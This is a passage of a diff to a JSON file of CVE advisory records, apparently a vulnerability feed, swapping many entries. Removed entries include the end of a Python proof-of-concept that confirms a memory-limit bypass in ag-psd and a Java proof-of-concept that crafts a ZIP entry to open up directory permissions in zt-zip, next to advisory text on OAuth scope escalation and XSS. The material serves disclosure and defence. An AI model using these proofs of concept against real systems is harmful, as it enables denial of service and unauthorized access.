enforced'}\")\n\n    if not exploited:\n        print(\"\\n[FAIL] Exploitation did not succeed.\")\n        result = {\n            \"passed\": False,\n            \"verdict\": \"FAIL\",\n            \"reason\": \"PoC 실행에서 메모리 제한 우회가 관측되지 않음. totalMemoryLimit이 예상과 달리 적용된 것으로 보임.\",\n            \"build_command\": \"docker build -t ag-psd-vuln-001 -f vuln-001/Dockerfile .\",\n            \"run_command\": \"docker run --rm ag-psd-vuln-001\",\n            \"poc_command\": \"python3 poc.py\",\n            \"evidence\": stdout + (\"\\n\" + stderr if stderr else \"\"),\n            \"artifacts\": [\"Dockerfile\", \"poc.py\"],\n        }\n    else:\n        print(\"\\n[PASS] VULN-001 confirmed: totalMemoryLimit=1024 was bypassed.\")\n        print(f\"       Allocated {layer_bytes // 1_000_000} MB from a {psd_bytes_reported}-byte PSD.\")\n        result = {\n            \"passed\": True,\n            \"verdict\": \"PASS\",\n            \"reason\": (\n                f\"totalMemoryLimit=1024(1KB) 옵션이 설정되었음에도 {layer_bytes:,}바이트({layer_bytes // 1_000_000}MB)의 레이어 이미지 버퍼가 할당됨. \"\n                f\"decodeLayerImageData(layer, reader)에서 reader.totalMemoryLimit이 options.memoryLimit으로 전달되지 않아 \"\n                f\"createImageDataBitDepth 내부의 사이즈 검사가 완전히 우회되는 것이 컨테이너 실행에서 관측적으로 확인됨.\"\n            ),\n            \"build_command\": \"docker build -t ag-psd-vuln-001 -f vuln-001/Dockerfile .\",\n            \"run_command\": \"docker run --rm ag-psd-vuln-001\",\n            \"poc_command\": \"python3 poc.py\",\n            \"evidence\": stdout,\n            \"artifacts\": [\"Dockerfile\", \"poc.py\"],\n        }\n\n    result_path = os.path.join(\n        os.environ.get(\"RESULT_DIR\", \"/tmp\"), \"phase2_result.json\"\n    )\n    with open(result_path, \"w\", encoding=\"utf-8\") as f:\n        json.dump(result, f, ensure_ascii=False, indent=2)\n    print(f\"\\n[*] Result written to {result_path}\")\n\n    sys.exit(0 if exploited else 1)\n\nif __name__ == \"__main__\":\n    main()\n```",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2026-11-09",
-      "modified": "2026-11-09",
-      "cwe": {
-        "cwe_id": "CWE-770",
-        "name": "Allocation of Resources Without Limits or Throttling"
-      },
-      "references": [
-        "https://github.com/Agamnentzar/ag-psd/security/advisories/GHSA-6w3r-6hpr-hp6p",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-63501",
-        "https://github.com/Agamnentzar/ag-psd/commit/57ea7d865238b6b7c8a2e976bcf2a77e03116e2f",
-        "https://github.com/Agamnentzar/ag-psd/releases/tag/31.0.3",
-        "https://github.com/advisories/GHSA-6w3r-6hpr-hp6p"
-      ],
-      "vulnerableProducts": [
-        "ag-psd npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-63499",
-      "summary": "### Summary\nWhen using one of the `ZipUtil.unpack` overloads, the file permissions of the output directory can be changed. For example, when the output directory was only accessible to the 'owner' it could be instead made accessible to every OS user.\n\n### Details\nWhen the name of a ZIP entry resolves to the output directory itself (e.g. the name `/`), the path traversal checks permit it and then perform actions on that directory, such as applying the file permissions of the ZIP entry to it.\n\n### PoC\nThis proof of concept requires an OS with support for POSIX file permissions. This issue itself is however not limited to those OS' with POSIX file permissions, see zt-zip's `ZTFilePermissionsUtil.fetchDefaultStrategy` which uses a fallback in that case.\n\n```java\n// Uses Apache Commons Compress to create the malicious ZIP file\n// The issue itself is however in how zt-zip processes that ZIP file\nimport org.apache.commons.compress.archivers.zip.AsiExtraField;\nimport org.apache.commons.compress.archivers.zip.ZipArchiveEntry;\nimport org.apache.commons.compress.archivers.zip.ZipArchiveOutputStream;\nimport org.apache.commons.compress.archivers.zip.ZipExtraField;\n\nimport org.zeroturnaround.zip.ZipUtil;\n\nimport java.nio.file.Files;\nimport java.nio.file.Path;\nimport java.util.Set;\n\npublic class ZtZipTest {\n    public static void main(String[] args) throws Exception {\n        Path zipPath = Path.of(\"permissions-change.zip\");\n\n        Path outputDir = Path.of(\"permissions-change\");\n        Files.deleteIfExists(outputDir);\n        Files.createDirectory(outputDir);\n        Files.setPosixFilePermissions(outputDir, Set.of());\n\n        // outputs \"[]\"\n        System.out.println(\"Permissions before: \" + Files.getPosixFilePermissions(outputDir));\n\n        createZip(zipPath);\n\n        ZipUtil.unpack(zipPath.toFile(), outputDir.toFile());\n\n        // outputs \"[..., OTHERS_EXECUTE, OTHERS_WRITE, OTHERS_READ, ...]\"\n        System.out.println(\"Permissions after: \" + Files.getPosixFilePermissions(outputDir));\n    }\n\n    public static void createZip(Path path) throws Exception {\n        try (ZipArchiveOutputStream zipStream = new ZipArchiveOutputStream(path)) {\n            var entry = new ZipArchiveEntry(\"/\");\n            // Set 'allow all' permissions\n            entry.setUnixMode(0b1_1111_1111);\n\n            AsiExtraField extraField = new AsiExtraField();\n            // Set 'allow all' permissions\n            extraField.setMode(0b1_1111_1111);\n            entry.setExtraFields(new ZipExtraField[] { extraField });\n            zipStream.putArchiveEntry(entry);\n            zipStream.closeArchiveEntry();\n        }\n    }\n}\n\n```\n\n### Impact\nAffected are users who use `ZipUtil.unpack` to unpack an untrusted ZIP file.",
-      "cvssScore": 6.9,
-      "severity": "Medium",
-      "published": "2026-11-09",
-      "modified": "2026-11-09",
-      "cwe": {
-        "cwe_id": "CWE-23",
-        "name": "Relative Path Traversal"
-      },
-      "references": [
-        "https://github.com/zeroturnaround/zt-zip/security/advisories/GHSA-v2g6-7r9j-v6px",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-63499",
-        "https://github.com/zeroturnaround/zt-zip/pull/191",
-        "https://github.com/zeroturnaround/zt-zip/commit/1b625467b4c3cd3a9bee9efc35bdef2f8d9c8dad",
-        "https://github.com/zeroturnaround/zt-zip/releases/tag/v1.18.1"
-      ],
-      "vulnerableProducts": [
-        "org.zeroturnaround:zt-zip maven"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-63198",
-      "summary": "In OAuth2 silent authorization (`prompt=none`), when the `scope` parameter was empty or omitted, all scopes registered for the OAuth client became eligible for issuance. However, the prior consent check was performed against the empty requested scope set. As a result, an attacker could obtain an access token with broader scopes than the user had previously consented to, without requiring additional consent.\n\n## Impact\n\nIf an attacker controls an OAuth client capable of receiving authorization codes, and a user has already consented to only a subset of that client’s scopes, the attacker may be able to obtain a token containing all scopes registered for that client by sending an authorization request with `prompt=none` and an empty or omitted `scope`.\n\nIf the user has not consented to the client at all, `consent_required` is returned as usual.\n\n## Patches\n\nThis issue has been fixed in v3.28.3. After the fix, the consent check for `prompt=none` verifies the scopes that will actually be issued, rather than the empty requested scope set. If the user has not consented to all scopes after expansion, `consent_required` is returned.\n\ntraQ also recommends revoking any existing OAuth tokens created before the fix if they were potentially affected.\n\n## Workarounds\n\nIf users cannot update immediately, they should apply the following mitigations:\n\n- Disable untrusted OAuth clients, minimize registered client scopes, and revoke existing tokens\n- Reject authorization requests with `prompt=none` where `scope` is empty or omitted",
-      "cvssScore": 7.3,
-      "severity": "High",
-      "published": "2026-11-09",
-      "modified": "2026-11-09",
-      "cwe": {
-        "cwe_id": "CWE-863",
-        "name": "Incorrect Authorization"
-      },
-      "references": [
-        "https://github.com/traPtitech/traQ/security/advisories/GHSA-8cfq-jgf7-8m27",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-63198",
-        "https://github.com/traPtitech/traQ/commit/5510fe8aa9bb15fc4755c78792381dbb03d576c3",
-        "https://github.com/traPtitech/traQ/releases/tag/v3.28.3",
-        "https://github.com/advisories/GHSA-8cfq-jgf7-8m27"
-      ],
-      "vulnerableProducts": [
-        "github.com/traPtitech/traQ go"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-63197",
-      "summary": "### Impact\n\nFor instances where `TRAQ_STORAGE_TYPE` is set to `local`, the file retrieval API `/files/{fileId}` could serve user-uploaded SVG or HTML files in a way that allowed them to be rendered directly in the browser.\n\nAs a result, an attacker who can upload files to traQ could upload a crafted SVG or HTML file and trick a victim into opening the file URL, allowing the attacker to execute arbitrary JavaScript in the victim's browser.\n\n### Patches\n\nThis issue has been fixed in v3.28.3.\n\nAfter this fix, the file retrieval API always adds the `Content-Disposition` header to its responses regardless of the value of the `dl` query parameter. This prevents user-uploaded files from being displayed directly in the browser.\n\n### Workarounds\n\nTo mitigate the impact of this issue, apply either of the following workarounds:\n\n* Change `TRAQ_STORAGE_TYPE` to a storage backend other than `local`.\n* Ensure that all requests to `/files/{fileId}` include `dl=1`.\n\nUsers of this application can reduce the risk of exploitation by avoiding suspicious file URLs.",
-      "cvssScore": 7.3,
-      "severity": "High",
-      "published": "2026-11-09",
-      "modified": "2026-11-09",
-      "cwe": {
-        "cwe_id": "CWE-79",
-        "name": "Improper Neutralization of Input During Web Page Generation"
-      },
-      "references": [
-        "https://github.com/traPtitech/traQ/security/advisories/GHSA-p74g-f95m-7fx7",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-63197",
-        "https://github.com/traPtitech/traQ/commit/3db29e7771661f6418d88d186d8ff7817f5d6b6e",
-        "https://github.com/traPtitech/traQ/releases/tag/v3.28.3",
-        "https://github.com/advisories/GHSA-p74g-f95m-7fx7"
-      ],
-      "vulnerableProducts": [
-        "github.com/traPtitech/traQ go"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1768",
-      "summary": "The character converters in the Spamhunter and Language ID modules for Symantec Brightmail AntiSpam 6.0.1 before patch 132 allow remote attackers to cause a denial of service (crash) via messages with the ISO-8859-10 character set, which is not recognized by the converters.",
+      "id": "CVE-2002-1220",
+      "summary": "BIND 8.3.x through 8.3.3 allows remote attackers to cause a denial of service (termination due to assertion failure) via a request for a subdomain that does not exist, with an OPT resource record with a large UDP payload size.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2004-12-17",
+      "published": "2002-11-29",
       "modified": null,
       "cwe": null,
       "references": [
-        "ftp://ftp.symantec.com/public/english_us_canada/products/sba/sba_60x/updates/p132_notes.htm",
-        "http://secunia.com/advisories/13489",
-        "http://www.kb.cert.org/vuls/id/697598",
-        "http://www.osvdb.org/12459",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/18530"
+        "http://bvlive01.iss.net/issEn/delivery/xforce/alertdetail.jsp?oid=21469",
+        "http://lists.apple.com/archives/Security-announce/2002/Nov/msg00000.html",
+        "http://marc.info/?l=bugtraq&m=103713117612842&w=2",
+        "http://marc.info/?l=bugtraq&m=103763574715133&w=2",
+        "http://online.securityfocus.com/advisories/4999"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0395",
-      "summary": "Ultimate PHP Board (UPB) 1.9 allows remote attackers to execute arbitrary PHP code with UPB administrator privileges via an HTTP request containing the code in the User-Agent header, which is executed when the administrator executes admin_iplog.php.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2003-07-02",
-      "modified": null,
-      "cwe": "CWE-94",
-      "references": [
-        "http://f0kp.iplus.ru/bz/024.en.txt",
-        "http://marc.info/?l=bugtraq&m=105379741528925&w=2",
-        "http://f0kp.iplus.ru/bz/024.en.txt",
-        "http://marc.info/?l=bugtraq&m=105379741528925&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0396",
-      "summary": "Buffer overflow in les for ATM on Linux (linux-atm) before 2.4.1, if used setuid, allows local users to gain privileges via a long -f command line argument.",
-      "cvssScore": 4.6,
+      "id": "CVE-2002-1221",
+      "summary": "BIND 8.x through 8.3.3 allows remote attackers to cause a denial of service (crash) via SIG RR elements with invalid expiry times, which are removed from the internal BIND database and later cause a null dereference.",
+      "cvssScore": 5,
       "severity": "Medium",
-      "published": "2003-07-02",
+      "published": "2002-11-29",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=105154433926396&w=2",
-        "http://marc.info/?l=bugtraq&m=105405560021979&w=2",
-        "http://sourceforge.net/project/shownotes.php?release_id=156242",
-        "http://www.securiteam.com/exploits/5EP0M1P9PO.html",
-        "http://www.securityfocus.com/bid/7437"
+        "http://bvlive01.iss.net/issEn/delivery/xforce/alertdetail.jsp?oid=21469",
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000546",
+        "http://lists.apple.com/archives/Security-announce/2002/Nov/msg00000.html",
+        "http://marc.info/?l=bugtraq&m=103713117612842&w=2",
+        "http://marc.info/?l=bugtraq&m=103763574715133&w=2"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-1038",
-      "summary": "Tiger 2.2.3 allows local users to overwrite arbitrary files via a symlink attack on various temporary files in Tiger's default working directory, as defined by the WORKDIR variable.",
+      "id": "CVE-2002-1247",
+      "summary": "Buffer overflow in LISa allows local users to gain access to a raw socket via a long LOGNAME environment variable for the resLISa daemon.",
       "cvssScore": 7.2,
       "severity": "High",
-      "published": "1998-06-26",
+      "published": "2002-11-29",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=90221103125976&w=2",
-        "http://marc.info/?l=bugtraq&m=90221103125976&w=2"
+        "http://archives.neohapsis.com/archives/vulnwatch/2002-q4/0068.html",
+        "http://marc.info/?l=bugtraq&m=103704823501757&w=2",
+        "http://marc.info/?l=bugtraq&m=103712329102632&w=2",
+        "http://marc.info/?l=bugtraq&m=103728981029342&w=2",
+        "http://www.ciac.org/ciac/bulletins/n-020.shtml"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1599",
-      "summary": "DansGuardian before 2.4.5-1 allows remote attackers to bypass content filtering rules via hex-encoded URLs.",
+      "id": "CVE-2002-1276",
+      "summary": "An incomplete fix for a cross-site scripting (XSS) vulnerability in SquirrelMail 1.2.8 calls the strip_tags function on the PHP_SELF value but does not save the result back to that variable, leaving it open to cross-site scripting attacks.",
+      "cvssScore": 4.3,
+      "severity": "Medium",
+      "published": "2002-11-29",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://bugs.debian.org/cgi-bin/bugreport.cgi?bug=167471",
+        "http://secunia.com/advisories/8220",
+        "http://www.debian.org/security/2002/dsa-191",
+        "http://www.iss.net/security_center/static/10634.php",
+        "http://www.redhat.com/support/errata/RHSA-2003-042.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1279",
+      "summary": "Multiple buffer overflows in conf.c for Masqmail 0.1.x before 0.1.17, and 0.2.x before 0.2.15, allow local users to gain privileges via certain entries in the configuration file (-C option).",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2002-11-29",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://lists.masqmail.cx/pipermail/masqmail/2002-November/000040.html",
+        "http://lists.masqmail.cx/pipermail/masqmail/2002-November/000041.html",
+        "http://www.debian.org/security/2002/dsa-194",
+        "http://www.iss.net/security_center/static/10605.php",
+        "http://www.securityfocus.com/bid/6164"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1281",
+      "summary": "Unknown vulnerability in the rlogin KIO subsystem (rlogin.protocol) of KDE 2.x 2.1 and later, and KDE 3.x 3.0.4 and earlier, allows local and remote attackers to execute arbitrary code via a certain URL.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2002-11-29",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-2003-012.0.txt",
+        "http://marc.info/?l=bugtraq&m=103712550205730&w=2",
+        "http://marc.info/?l=bugtraq&m=103728981029342&w=2",
+        "http://secunia.com/advisories/8298",
+        "http://www.debian.org/security/2002/dsa-204"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1282",
+      "summary": "Unknown vulnerability in the telnet KIO subsystem (telnet.protocol) of KDE 2.x 2.1 and later allows local and remote attackers to execute arbitrary code via a certain URL.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2002-11-29",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-2003-012.0.txt",
+        "http://marc.info/?l=bugtraq&m=103712550205730&w=2",
+        "http://marc.info/?l=bugtraq&m=103728981029342&w=2",
+        "http://secunia.com/advisories/8298",
+        "http://www.debian.org/security/2002/dsa-204"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0868",
+      "summary": "The default configuration of Apache 1.3.12 in SuSE Linux 6.4 allows remote attackers to read source code for CGI scripts by replacing the /cgi-bin/ in the requested URL with /cgi-bin-sdb/.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-11-14",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/linux/suse/2000-q3/0906.html",
+        "http://www.atstake.com/research/advisories/2000/a090700-2.txt",
+        "http://www.securityfocus.com/bid/1658",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5197",
+        "http://archives.neohapsis.com/archives/linux/suse/2000-q3/0906.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0688",
+      "summary": "ZCatalog plug-in index support capability for Zope 2.4.0 through 2.5.1 allows anonymous users and untrusted code to bypass access restrictions and call arbitrary methods of catalog indexes.",
       "cvssScore": 7.5,
       "severity": "High",
       "published": "2002-07-23",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://dansguardian.org/?page=history",
-        "http://dansguardian.org/?page=knownbugs",
-        "http://www.kb.cert.org/vuls/id/940203",
-        "http://www.securityfocus.com/bid/5291",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/9681"
+        "http://www.debian.org/security/2004/dsa-490",
+        "http://www.iss.net/security_center/static/9610.php",
+        "http://www.redhat.com/support/errata/RHSA-2002-060.html",
+        "http://www.securityfocus.com/bid/5812",
+        "http://www.zope.org/Products/Zope/Hotfix_2002-06-14/security_alert"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0014",
-      "summary": "URL-handling code in Pine 4.43 and earlier allows remote attackers to execute arbitrary commands via a URL enclosed in single quotes and containing shell metacharacters (&).",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-07-26",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000460",
-        "http://marc.info/?l=bugtraq&m=101027841605918&w=2",
-        "http://rhn.redhat.com/errata/RHSA-2002-009.html",
-        "http://www.securityfocus.com/bid/3815",
-        "http://www1.itrc.hp.com/service/cki/docDisplay.do?docId=HPSBTL0201-015"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0031",
-      "summary": "Buffer overflows in Yahoo! Messenger 5,0,0,1064 and earlier allows remote attackers to execute arbitrary code via a ymsgr URI with long arguments to (1) call, (2) sendim, (3) getimv, (4) chat, (5) addview, or (6) addfriend.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2002-07-26",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://online.securityfocus.com/archive/1/274223",
-        "http://www.cert.org/advisories/CA-2002-16.html",
-        "http://www.kb.cert.org/vuls/id/137115",
-        "http://www.securityfocus.com/bid/4837",
-        "http://online.securityfocus.com/archive/1/274223"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0032",
-      "summary": "Yahoo! Messenger 5,0,0,1064 and earlier allows remote attackers to execute arbitrary script as other users via the addview parameter of a ymsgr URI.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-07-26",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://online.securityfocus.com/archive/1/274223",
-        "http://www.cert.org/advisories/CA-2002-16.html",
-        "http://www.iss.net/security_center/static/9184.php",
-        "http://www.kb.cert.org/vuls/id/172315",
-        "http://www.securityfocus.com/bid/4838"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-106615",
-      "summary": "ColdFusion is affected by an Incorrect Authorization vulnerability that could result in arbitrary code execution in the context of the current user. A low-privileged attacker could exploit this vulnerability to execute arbitrary code. Exploitation of this issue does not require user interaction. Scope is changed.",
-      "cvssScore": 7.1,
-      "severity": "High",
-      "published": "2026-10-13",
-      "modified": "2026-10-13",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-106615",
-        "https://www.adobe.com/trust/security/products/coldfusion/apsb26-144.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-106624",
-      "summary": "ColdFusion is affected by an Improper Control of Generation of Code ('Code Injection') vulnerability that could result in arbitrary code execution in the context of the current user. An attacker could exploit this vulnerability to execute arbitrary code. Exploitation of this issue does not require user interaction. Scope is changed.",
-      "cvssScore": 9.3,
-      "severity": "Critical",
-      "published": "2026-10-13",
-      "modified": "2026-10-13",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-106624",
-        "https://www.adobe.com/trust/security/products/coldfusion/apsb26-144.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-106623",
-      "summary": "ColdFusion is affected by an Incorrect Authorization vulnerability that could lead to disclosure of sensitive memory. An attacker could leverage this vulnerability to disclose sensitive information. Exploitation of this issue does not require user interaction.",
-      "cvssScore": 5.3,
-      "severity": "Medium",
-      "published": "2026-10-13",
-      "modified": "2026-10-13",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-106623",
-        "https://www.adobe.com/trust/security/products/coldfusion/apsb26-144.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-106620",
-      "summary": "ColdFusion is affected by an Incorrect Authorization vulnerability that could result in a Security feature bypass. A low-privileged attacker could leverage this vulnerability to bypass security measures and gain unauthorized write access. Exploitation of this issue does not require user interaction. Scope is changed.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2026-10-13",
-      "modified": "2026-10-13",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-106620",
-        "https://www.adobe.com/trust/security/products/coldfusion/apsb26-144.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-106618",
-      "summary": "ColdFusion is affected by an Incorrect Authorization vulnerability that could result in arbitrary code execution in the context of the current user. A low-privileged attacker could exploit this vulnerability to execute arbitrary code. Exploitation of this issue does not require user interaction. Scope is changed.",
-      "cvssScore": 7.1,
-      "severity": "High",
-      "published": "2026-10-13",
-      "modified": "2026-10-13",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-106618",
-        "https://www.adobe.com/trust/security/products/coldfusion/apsb26-144.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-104587",
-      "summary": "blob42 gosuki through commit 6e2bf34 contains a Stored Cross-Site Scripting (XSS) vulnerability. The application uses text/template instead of html/template, failing to perform context-aware auto-escaping on the URL and DisplayURL fields of bookmarks in internal/webui/templates/bookmarks.html. An attacker can craft a malicious bookmark URL containing HTML attribute-breaking payloads that execute arbitrary JavaScript in the victim's browser context when rendered in the local web interface.",
-      "cvssScore": null,
-      "severity": "Unknown",
-      "published": "2026-10-13",
-      "modified": "2026-10-13",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-104587",
-        "https://github.com/AmalJafarzade/CVE-2026-104587",
-        "https://github.com/blob42/gosuki"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0849",
-      "summary": "Denial of service in BIND named via maxdname.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "1999-11-10",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-1999-034.1.txt",
-        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/194",
-        "http://www.securityfocus.com/bid/788",
-        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-1999-034.1.txt",
-        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/194"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0851",
-      "summary": "Denial of service in BIND named via naptr.",
+      "id": "CVE-2002-0701",
+      "summary": "ktrace in BSD-based operating systems allows the owner of a process with special privileges to trace the process after its privileges have been lowered, which may allow the owner to obtain sensitive information that the process obtained while it was running with the extra privileges.",
       "cvssScore": 2.1,
       "severity": "Low",
-      "published": "1999-11-10",
+      "published": "2002-07-23",
       "modified": null,
       "cwe": null,
       "references": [
-        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-1999-034.1.txt",
-        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/194",
-        "http://www.securityfocus.com/bid/788",
-        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-1999-034.1.txt",
-        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/194"
+        "http://marc.info/?l=bugtraq&m=102650797504351&w=2",
+        "http://www.iss.net/security_center/static/9474.php",
+        "http://www.openbsd.org/errata.html#ktrace",
+        "http://www.securityfocus.com/bid/5133",
+        "http://marc.info/?l=bugtraq&m=102650797504351&w=2"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-0262",
-      "summary": "Hylafax faxsurvey CGI script on Linux allows remote attackers to execute arbitrary commands via shell metacharacters in the query string.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "1998-08-04",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/bid/2056",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/1532",
-        "http://www.securityfocus.com/bid/2056",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/1532"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1417",
-      "summary": "Format string vulnerability in AnswerBook2 (AB2) web server dwhttpd 3.1a4 allows remote attackers to cause a denial of service and possibly execute arbitrary commands via encoded % characters in an HTTP request, which is improperly logged.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "1998-08-23",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/archive/1/10383",
-        "http://www.securityfocus.com/bid/253",
-        "http://www.securityfocus.com/archive/1/10383",
-        "http://www.securityfocus.com/bid/253"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0605",
-      "summary": "An incorrect configuration of the Order Form 1.0 shopping cart  CGI program could disclose private information.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "1999-04-01",
-      "modified": null,
-      "cwe": "CWE-200",
-      "references": [
-        "http://marc.info/?l=bugtraq&m=92462991805485&w=2",
-        "http://marc.info/?l=bugtraq&m=92462991805485&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-2175",
-      "summary": "phpSquidPass before 0.2 uses an incomplete regular expression to find a matching username in its database, which allows remote authenticated attackers to effectively delete other usernames via a short username that matches the end of the targeted username.",
-      "cvssScore": 4,
-      "severity": "Medium",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=102508071021631&w=2",
-        "http://sourceforge.net/forum/forum.php?forum_id=188359",
-        "http://www.iss.net/security_center/static/9417.php",
-        "http://www.securityfocus.com/bid/5090",
-        "http://marc.info/?l=bugtraq&m=102508071021631&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-2044",
-      "summary": "Cross-site scripting (XSS) vulnerability in x_stat_admin.php in x-stat 2.3 and earlier allows remote attackers to inject arbitrary web script or HTML via a parameter to the phpinfo action.",
-      "cvssScore": 4.3,
-      "severity": "Medium",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://seclists.org/lists/vuln-dev/2002/Mar/0156.html",
-        "http://securitytracker.com/id?1003827",
-        "http://www.ifrance.com/kitetoua/tuto/x_holes.txt",
-        "http://www.iss.net/security_center/static/8468.php",
-        "http://www.securityfocus.com/bid/4281"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-2045",
-      "summary": "x_stat_admin.php in x-stat 2.3 and earlier allows remote attackers to (1) execute PHP commands such as phpinfo or (2) obtain the full path of the web server via an invalid action parameter, which leaks the pathname in an error message.",
+      "id": "CVE-2026-56592",
+      "summary": "HCL BigFix Service Management is affected by an Improper Authentication validation vulnerability related to inadequate account lockouts, which could allow an unauthenticated attacker to execute sustained brute-force attacks against the login interface, resulting in unauthorized system access.",
       "cvssScore": 6.4,
       "severity": "Medium",
-      "published": "2002-12-31",
-      "modified": null,
+      "published": "2026-09-18",
+      "modified": "2026-09-18",
       "cwe": null,
       "references": [
-        "http://seclists.org/lists/vuln-dev/2002/Mar/0156.html",
-        "http://securitytracker.com/id?1003827",
-        "http://www.ifrance.com/kitetoua/tuto/x_holes.txt",
-        "http://www.securityfocus.com/bid/4279",
-        "http://www.securityfocus.com/bid/4280"
